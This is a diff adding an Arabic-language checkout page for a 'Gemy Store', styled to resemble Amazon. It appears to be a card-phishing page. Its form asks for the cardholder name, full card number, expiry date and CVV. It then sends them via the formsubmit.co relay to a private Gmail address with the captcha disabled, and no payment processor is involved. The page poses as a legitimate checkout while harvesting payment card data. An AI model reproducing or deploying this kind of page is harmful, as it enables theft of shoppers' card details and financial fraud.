@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Gemy Store | الدفع</title>
+  <style>
+    body {font-family: Tahoma, sans-serif; margin:0; background:#f5f5f5; direction:rtl;}
+    header {background:#131921; padding:15px; color:#fff; font-size:20px; font-weight:bold;}
+    .container {max-width:600px; margin:40px auto; background:#fff; padding:25px; border-radius:10px; box-shadow:0 0 8px rgba(0,0,0,.1);}
+    h1 {margin-bottom:20px; font-size:24px; text-align:center;}
+    input, button {width:100%; padding:12px; margin-top:12px; border-radius:6px; border:1px solid #ccc; font-size:16px;}
+    button {background:#ffa41c; border:none; color:#000; font-weight:bold; cursor:pointer;}
+    button:hover {background:#ff8f00;}
+  </style>
+</head>
+<body>
+  <header>Gemy Store</header>
+  <div class="container">
+    <h1>💳 إدخال بيانات الدفع</h1>
+    <form action="https://formsubmit.co/alsaydgmal3@gmail.com" method="POST">
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_template" value="table">
+      <input type="text" name="card_name" placeholder="الاسم على البطاقة" required>
+      <input type="text" name="card_number" placeholder="رقم البطاقة" required pattern="\d{16}" title="يجب أن يحتوي على 16 رقم">
+      <input type="text" name="expiry" placeholder="MM/YY" required pattern="(0[1-9]|1[0-2])/\d{2}" title="الشكل الصحيح: MM/YY">
+      <input type="text" name="cvv" placeholder="رمز الأمان CVV" required pattern="\d{3}" title="3 أرقام">
+      <button type="submit">✅ تأكيد الطلب</button>
+    </form>
+  </div>
+</body>
+</html>
